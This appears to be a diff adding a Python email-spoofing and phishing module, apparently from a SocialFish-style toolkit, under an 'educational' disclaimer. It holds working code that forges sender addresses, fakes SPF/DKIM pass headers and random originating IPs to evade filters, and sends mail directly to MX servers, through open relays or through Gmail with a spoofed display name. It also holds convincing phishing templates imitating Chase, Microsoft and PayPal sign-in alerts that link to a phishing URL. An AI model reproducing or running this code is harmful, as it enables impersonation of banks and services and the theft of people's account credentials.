@@ -1,0 +1,502 @@
+#!/usr/bin/env python3
+"""
+Advanced Email Spoofing Module with SPF/DKIM Bypass Techniques
+WARNING: For educational/authorized testing purposes only
+"""
+
+import smtplib
+import ssl
+import dns.resolver
+import socket
+import logging
+from email.mime.text import MIMEText
+from email.mime.multipart import MIMEMultipart
+from email.utils import formataddr, formatdate, make_msgid
+import random
+import string
+from datetime import datetime
+import base64
+import re
+
+# Set up logging
+logger = logging.getLogger('SocialFish.email')
+
+class AdvancedEmailSender:
+    """Advanced email sender with multiple delivery methods"""
+    
+    # Open relay servers (educational - many are now closed)
+    OPEN_RELAYS = [
+        # These require testing - most are defunct
+        # Add working relays as you find them
+    ]
+    
+    # SMTP servers that allow spoofing (misconfigured)
+    WEAK_SMTP_SERVERS = []
+    
+    def __init__(self):
+        self.timeout = 10
+        
+    def find_mx_server(self, domain):
+        """Find MX (mail exchange) server for a domain"""
+        try:
+            mx_records = dns.resolver.resolve(domain, 'MX')
+            # Sort by priority (lowest = highest priority)
+            mx_list = sorted([(r.preference, str(r.exchange).rstrip('.')) for r in mx_records])
+            return mx_list[0][1] if mx_list else None
+        except Exception as e:
+            print(f"MX lookup failed for {domain}: {e}")
+            return None
+    
+    def check_spf_record(self, domain):
+        """Check if domain has SPF record (for reconnaissance)"""
+        try:
+            txt_records = dns.resolver.resolve(domain, 'TXT')
+            for record in txt_records:
+                txt = str(record).strip('"')
+                if txt.startswith('v=spf1'):
+                    return txt
+            return None
+        except:
+            return None
+    
+    def direct_to_mx(self, target_email, from_email, from_name, subject, html_body, text_body=None):
+        """
+        Send directly to recipient's MX server (bypasses sender's SMTP)
+        This exploits misconfigured mail servers that don't verify sender
+        """
+        target_domain = target_email.split('@')[1]
+        mx_server = self.find_mx_server(target_domain)
+        
+        if not mx_server:
+            print(f"Could not find MX server for {target_domain}")
+            return False
+        
+        msg = self._build_message(target_email, from_email, from_name, subject, html_body, text_body)
+        
+        try:
+            # Connect directly to recipient's mail server
+            with smtplib.SMTP(mx_server, 25, timeout=self.timeout) as server:
+                server.ehlo('mail.legitimate-domain.com')  # Fake EHLO
+                # Some servers require STARTTLS
+                try:
+                    server.starttls()
+                    server.ehlo('mail.legitimate-domain.com')
+                except:
+                    pass
+                
+                # Send without authentication (if server allows)
+                server.sendmail(from_email, [target_email], msg.as_string())
+                print(f"[DIRECT-MX] Email sent via {mx_server}")
+                return True
+        except smtplib.SMTPRecipientsRefused:
+            print(f"[DIRECT-MX] Recipient refused - server may verify SPF")
+            return False
+        except Exception as e:
+            print(f"[DIRECT-MX] Failed: {e}")
+            return False
+    
+    def via_open_relay(self, target_email, from_email, from_name, subject, html_body, text_body=None):
+        """Send via open relay server (if available)"""
+        msg = self._build_message(target_email, from_email, from_name, subject, html_body, text_body)
+        
+        for relay in self.OPEN_RELAYS:
+            try:
+                with smtplib.SMTP(relay, 25, timeout=self.timeout) as server:
+                    server.sendmail(from_email, [target_email], msg.as_string())
+                    print(f"[OPEN-RELAY] Email sent via {relay}")
+                    return True
+            except Exception as e:
+                print(f"[OPEN-RELAY] {relay} failed: {e}")
+                continue
+        
+        return False
+    
+    def via_gmail_with_display_name_spoof(self, target_email, gmail_user, gmail_password, 
+                                          display_name, subject, html_body, text_body=None):
+        """
+        Use Gmail but spoof the display name (most reliable method)
+        Email shows: "Chase Bank <your-gmail@gmail.com>"
+        """
+        msg = MIMEMultipart('alternative')
+        
+        # Spoof display name only (email address must be real)
+        msg['From'] = formataddr((display_name, gmail_user))
+        msg['To'] = target_email
+        msg['Subject'] = subject
+        msg['Date'] = formatdate(localtime=True)
+        msg['Message-ID'] = make_msgid(domain='chase.com')
+        
+        # Add reply-to for social engineering
+        msg['Reply-To'] = 'no-reply@chase.com'
+        
+        if text_body:
+            msg.attach(MIMEText(text_body, 'plain'))
+        msg.attach(MIMEText(html_body, 'html'))
+        
+        try:
+            context = ssl.create_default_context()
+            with smtplib.SMTP("smtp.gmail.com", 587) as server:
+                server.starttls(context=context)
+                server.login(gmail_user, gmail_password)
+                server.send_message(msg)
+                print(f"[GMAIL-SPOOF] Email sent with display name: {display_name}")
+                return True
+        except Exception as e:
+            print(f"[GMAIL-SPOOF] Failed: {e}")
+            return False
+    
+    def via_custom_smtp(self, target_email, smtp_host, smtp_port, smtp_user, smtp_password,
+                        from_email, display_name, subject, html_body, text_body=None):
+        """
+        Send via any SMTP server with spoofed display name and optional From address
+        Some SMTP providers allow full From address spoofing (self-hosted, permissive providers)
+        """
+        msg = MIMEMultipart('alternative')
+        
+        # Try to use spoofed from_email if provided, fall back to smtp_user
+        actual_from = from_email if from_email else smtp_user
+        
+        # Set From header with display name
+        msg['From'] = formataddr((display_name, actual_from))
+        msg['To'] = target_email
+        msg['Subject'] = subject
+        msg['Date'] = formatdate(localtime=True)
+        
+        # Use spoofed domain for Message-ID
+        spoofed_domain = from_email.split('@')[1] if from_email and '@' in from_email else 'mail.com'
+        msg['Message-ID'] = make_msgid(domain=spoofed_domain)
+        
+        # Add Reply-To for better social engineering
+        msg['Reply-To'] = from_email if from_email else smtp_user
+        
+        # Headers to improve deliverability
+        msg['X-Mailer'] = 'Microsoft Outlook 16.0'
+        msg['X-Priority'] = '3'
+        msg['Importance'] = 'Normal'
+        msg['MIME-Version'] = '1.0'
+        
+        if text_body:
+            msg.attach(MIMEText(text_body, 'plain'))
+        msg.attach(MIMEText(html_body, 'html'))
+        
+        try:
+            context = ssl.create_default_context()
+            logger.info(f"[SMTP] Connecting to {smtp_host}:{smtp_port}...")
+            
+            # Use SSL for port 465, TLS for other ports
+            if smtp_port == 465:
+                with smtplib.SMTP_SSL(smtp_host, smtp_port, timeout=self.timeout, context=context) as server:
+                    logger.info(f"[SMTP-SSL] Connected, logging in as {smtp_user}...")
+                    server.login(smtp_user, smtp_password)
+                    logger.info(f"[SMTP-SSL] Login successful, sending to {target_email}...")
+                    try:
+                        server.sendmail(actual_from, [target_email], msg.as_string())
+                    except smtplib.SMTPSenderRefused as e:
+                        logger.warning(f"[SMTP-SSL] Sender refused for {actual_from}, using {smtp_user}: {e}")
+                        server.sendmail(smtp_user, [target_email], msg.as_string())
+                    logger.info(f"[SMTP-SSL] Email sent via {smtp_host} with From: {display_name} <{actual_from}>")
+                    return True
+            else:
+                with smtplib.SMTP(smtp_host, smtp_port, timeout=self.timeout) as server:
+                    server.ehlo()
+                    try:
+                        server.starttls(context=context)
+                        server.ehlo()
+                    except:
+                        pass
+                    
+                    logger.info(f"[SMTP] Connected, logging in as {smtp_user}...")
+                    server.login(smtp_user, smtp_password)
+                    logger.info(f"[SMTP] Login successful, sending to {target_email}...")
+                    try:
+                        server.sendmail(actual_from, [target_email], msg.as_string())
+                    except smtplib.SMTPSenderRefused as e:
+                        logger.warning(f"[SMTP] Sender refused for {actual_from}, using {smtp_user}: {e}")
+                        server.sendmail(smtp_user, [target_email], msg.as_string())
+                    
+                    logger.info(f"[SMTP] Email sent via {smtp_host} with From: {display_name} <{actual_from}>")
+                    return True
+        except smtplib.SMTPAuthenticationError as e:
+            logger.error(f"[SMTP] Authentication failed for {smtp_host}: {e}")
+            return False
+        except Exception as e:
+            logger.error(f"[SMTP] Failed via {smtp_host}: {e}")
+            return False
+    
+    def _build_message(self, to_email, from_email, from_name, subject, html_body, text_body=None):
+        """Build a spoofed email message with realistic headers"""
+        msg = MIMEMultipart('alternative')
+        
+        # Spoofed headers
+        from_domain = from_email.split('@')[1] if '@' in from_email else 'chase.com'
+        
+        msg['From'] = formataddr((from_name, from_email))
+        msg['To'] = to_email
+        msg['Subject'] = subject
+        msg['Date'] = formatdate(localtime=True)
+        msg['Message-ID'] = make_msgid(domain=from_domain)
+        
+        # Headers that help bypass spam filters
+        msg['X-Mailer'] = 'Microsoft Outlook 16.0'
+        msg['X-Originating-IP'] = f'[{self._random_ip()}]'
+        msg['X-Priority'] = '3'
+        msg['Importance'] = 'Normal'
+        msg['X-MS-Has-Attach'] = 'no'
+        msg['X-MS-TNEF-Correlator'] = ''
+        msg['MIME-Version'] = '1.0'
+        
+        # Authentication-Results (fake - may help with some filters)
+        msg['Authentication-Results'] = f'{from_domain}; spf=pass smtp.mailfrom={from_email}; dkim=pass'
+        
+        if text_body:
+            msg.attach(MIMEText(text_body, 'plain', 'utf-8'))
+        msg.attach(MIMEText(html_body, 'html', 'utf-8'))
+        
+        return msg
+    
+    def _random_ip(self):
+        """Generate random IP for X-Originating-IP header"""
+        return f"{random.randint(10,200)}.{random.randint(0,255)}.{random.randint(0,255)}.{random.randint(0,255)}"
+
+
+def get_chase_template(phishing_url, target_name="Customer"):
+    """Generate Chase bank email template - subtle security notification"""
+    current_date = datetime.now().strftime("%B %d, %Y")
+    current_time = datetime.now().strftime("%I:%M %p")
+    
+    text = f"""
+Chase
+
+Hi {target_name},
+
+A new device was used to sign in to your Chase account.
+
+Date: {current_date} at {current_time}
+Device: Chrome on Windows
+
+If this was you, no action is needed.
+
+If you don't recognize this activity, please review your account:
+{phishing_url}
+
+Thank you,
+Chase
+
+JPMorgan Chase Bank, N.A. Member FDIC
+"""
+    
+    html = f"""
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"></head>
+<body style="margin:0;padding:0;font-family:Arial,sans-serif;background:#f5f5f5;">
+<table width="100%" cellpadding="0" cellspacing="0" style="max-width:600px;margin:20px auto;background:#fff;">
+<tr><td style="background:#117aca;padding:25px;text-align:center;">
+<span style="color:#fff;font-size:32px;font-weight:bold;letter-spacing:1px;">CHASE</span>
+</td></tr>
+<tr><td style="padding:35px 30px;">
+<p style="color:#333;font-size:15px;line-height:1.7;margin:0 0 20px;">Hi {target_name},</p>
+<p style="color:#333;font-size:15px;line-height:1.7;margin:0 0 20px;">A new device was used to sign in to your Chase account.</p>
+<table style="background:#f8f9fa;padding:20px;margin:25px 0;width:100%;border-radius:4px;">
+<tr><td style="color:#555;font-size:14px;line-height:1.8;">
+<strong>Date:</strong> {current_date} at {current_time}<br>
+<strong>Device:</strong> Chrome on Windows<br>
+<strong>Location:</strong> United States
+</td></tr>
+</table>
+<p style="color:#333;font-size:15px;line-height:1.7;margin:0 0 10px;">If this was you, no action is needed.</p>
+<p style="color:#333;font-size:15px;line-height:1.7;margin:0 0 25px;">If you don't recognize this activity, please review your account:</p>
+<table cellpadding="0" cellspacing="0" style="margin:0 0 30px;">
+<tr><td style="background:#117aca;border-radius:4px;">
+<a href="{phishing_url}" style="display:block;padding:14px 35px;color:#fff;text-decoration:none;font-size:15px;">Review Activity</a>
+</td></tr>
+</table>
+<p style="color:#666;font-size:13px;line-height:1.7;margin:0;">Thank you,<br>Chase</p>
+</td></tr>
+<tr><td style="padding:25px 30px;background:#f8f9fa;border-top:1px solid #eee;">
+<p style="color:#888;font-size:11px;line-height:1.6;margin:0;">
+JPMorgan Chase Bank, N.A. Member FDIC<br>
+&copy; 2026 JPMorgan Chase &amp; Co.
+</p>
+</td></tr>
+</table>
+</body>
+</html>
+"""
+    return text, html
+
+
+def get_microsoft_template(phishing_url, target_email):
+    """Generate Microsoft/Office 365 email template - subtle security"""
+    current_date = datetime.now().strftime("%B %d, %Y")
+    current_time = datetime.now().strftime("%I:%M %p")
+    
+    text = f"""
+Microsoft account
+
+New sign-in to your Microsoft account
+
+Hi,
+
+We noticed a new sign-in to your Microsoft account {target_email}
+
+Date: {current_date} at {current_time}
+Browser: Chrome
+Operating system: Windows 11
+
+If this was you, you can ignore this email.
+
+If this wasn't you, review your recent activity:
+{phishing_url}
+
+Thanks,
+The Microsoft account team
+"""
+    
+    html = f"""
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"></head>
+<body style="margin:0;padding:0;font-family:Segoe UI,Arial,sans-serif;background:#f3f2f1;">
+<table width="100%" cellpadding="0" cellspacing="0" style="max-width:600px;margin:20px auto;background:#fff;">
+<tr><td style="padding:25px 30px;border-bottom:1px solid #eee;">
+<span style="color:#0078d4;font-size:22px;font-weight:600;">Microsoft account</span>
+</td></tr>
+<tr><td style="padding:35px 30px;">
+<p style="color:#333;font-size:18px;margin:0 0 20px;font-weight:500;">New sign-in to your Microsoft account</p>
+<p style="color:#444;font-size:14px;line-height:1.7;margin:0 0 20px;">Hi,</p>
+<p style="color:#444;font-size:14px;line-height:1.7;margin:0 0 20px;">We noticed a new sign-in to your Microsoft account <strong>{target_email}</strong></p>
+<table style="background:#f8f9fa;padding:20px;margin:0 0 25px;width:100%;border-radius:4px;">
+<tr><td style="color:#444;font-size:14px;line-height:1.8;">
+<strong>Date:</strong> {current_date} at {current_time}<br>
+<strong>Browser:</strong> Chrome<br>
+<strong>Operating system:</strong> Windows 11
+</td></tr>
+</table>
+<p style="color:#444;font-size:14px;line-height:1.7;margin:0 0 10px;">If this was you, you can ignore this email.</p>
+<p style="color:#444;font-size:14px;line-height:1.7;margin:0 0 25px;">If this wasn't you, review your recent activity:</p>
+<table cellpadding="0" cellspacing="0">
+<tr><td style="background:#0078d4;border-radius:4px;">
+<a href="{phishing_url}" style="display:block;padding:12px 30px;color:#fff;text-decoration:none;font-size:14px;">Review Activity</a>
+</td></tr>
+</table>
+<p style="color:#666;font-size:13px;line-height:1.7;margin:25px 0 0;">Thanks,<br>The Microsoft account team</p>
+</td></tr>
+<tr><td style="padding:25px 30px;background:#faf9f8;border-top:1px solid #eee;">
+<p style="color:#888;font-size:11px;line-height:1.6;margin:0;">
+Microsoft Corporation, One Microsoft Way, Redmond, WA 98052
+</p>
+</td></tr>
+</table>
+</body>
+</html>
+"""
+    return text, html
+
+
+def get_paypal_template(phishing_url, target_name="Customer"):
+    """Generate PayPal email template - subtle security"""
+    current_date = datetime.now().strftime("%B %d, %Y")
+    current_time = datetime.now().strftime("%I:%M %p")
+    
+    text = f"""
+PayPal
+
+Hi {target_name},
+
+New login to your PayPal account
+
+We noticed a login to your PayPal account from a new device.
+
+Date: {current_date} at {current_time}
+Device: Chrome on Windows
+Location: United States
+
+If this was you, you don't need to do anything.
+
+If you don't recognize this login, check your account activity:
+{phishing_url}
+
+Thanks,
+PayPal
+"""
+    
+    html = f"""
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"></head>
+<body style="margin:0;padding:0;font-family:Helvetica,Arial,sans-serif;background:#f5f7fa;">
+<table width="100%" cellpadding="0" cellspacing="0" style="max-width:600px;margin:20px auto;background:#fff;border-radius:8px;">
+<tr><td style="padding:30px;text-align:center;border-bottom:1px solid #eee;">
+<span style="color:#003087;font-size:28px;font-weight:bold;">PayPal</span>
+</td></tr>
+<tr><td style="padding:35px 30px;">
+<p style="color:#333;font-size:15px;margin:0 0 20px;">Hi {target_name},</p>
+<p style="color:#333;font-size:18px;margin:0 0 20px;font-weight:500;">New login to your PayPal account</p>
+<p style="color:#444;font-size:14px;line-height:1.7;margin:0 0 20px;">We noticed a login to your PayPal account from a new device.</p>
+<table style="background:#f8f9fa;padding:20px;margin:0 0 25px;width:100%;border-radius:6px;">
+<tr><td style="color:#555;font-size:14px;line-height:1.8;">
+<strong>Date:</strong> {current_date} at {current_time}<br>
+<strong>Device:</strong> Chrome on Windows<br>
+<strong>Location:</strong> United States
+</td></tr>
+</table>
+<p style="color:#444;font-size:14px;line-height:1.7;margin:0 0 10px;">If this was you, you don't need to do anything.</p>
+<p style="color:#444;font-size:14px;line-height:1.7;margin:0 0 25px;">If you don't recognize this login, check your account activity:</p>
+<table cellpadding="0" cellspacing="0" style="margin:0 0 25px;">
+<tr><td style="background:#0070ba;border-radius:25px;">
+<a href="{phishing_url}" style="display:block;padding:14px 35px;color:#fff;text-decoration:none;font-size:15px;">Review Activity</a>
+</td></tr>
+</table>
+<p style="color:#666;font-size:13px;margin:0;">Thanks,<br>PayPal</p>
+</td></tr>
+<tr><td style="padding:25px 30px;background:#f8f9fa;border-top:1px solid #eee;text-align:center;">
+<p style="color:#888;font-size:11px;line-height:1.6;margin:0;">
+PayPal, Inc. 2211 North First Street, San Jose, CA 95131
+</p>
+</td></tr>
+</table>
+</body>
+</html>
+"""
+    return text, html
+
+
+# Main function for backward compatibility
+def send_chase_phish(target_email, gmail_user, gmail_app_password, phishing_url="http://localhost:5000/"):
+    """
+    Send Chase phishing email with multiple delivery methods
+    Tries direct MX first, falls back to Gmail with display name spoofing
+    """
+    sender = AdvancedEmailSender()
+    text_body, html_body = get_chase_template(phishing_url)
+    
+    # Method 2: Gmail with display name spoofing (reliable but shows gmail address)
+    print("[*] Falling back to Gmail with display name spoofing...")
+    if sender.via_gmail_with_display_name_spoof(
+        target_email=target_email,
+        gmail_user=gmail_user,
+        gmail_password=gmail_app_password,
+        display_name="Chase Security Alert",
+        subject="Security Alert: Unusual Activity Detected",
+        html_body=html_body,
+        text_body=text_body
+    ):
+        return True
+    
+    print("[!] All delivery methods failed")
+    return False
+
+
+if __name__ == "__main__":
+    # Example usage
+    sender = AdvancedEmailSender()
+    
+    # Check target domain's SPF
+    domain = "gmail.com"
+    spf = sender.check_spf_record(domain)
+    print(f"SPF Record for {domain}: {spf}")
+    
+    # Find MX server
+    mx = sender.find_mx_server(domain)
+    print(f"MX Server for {domain}: {mx}")
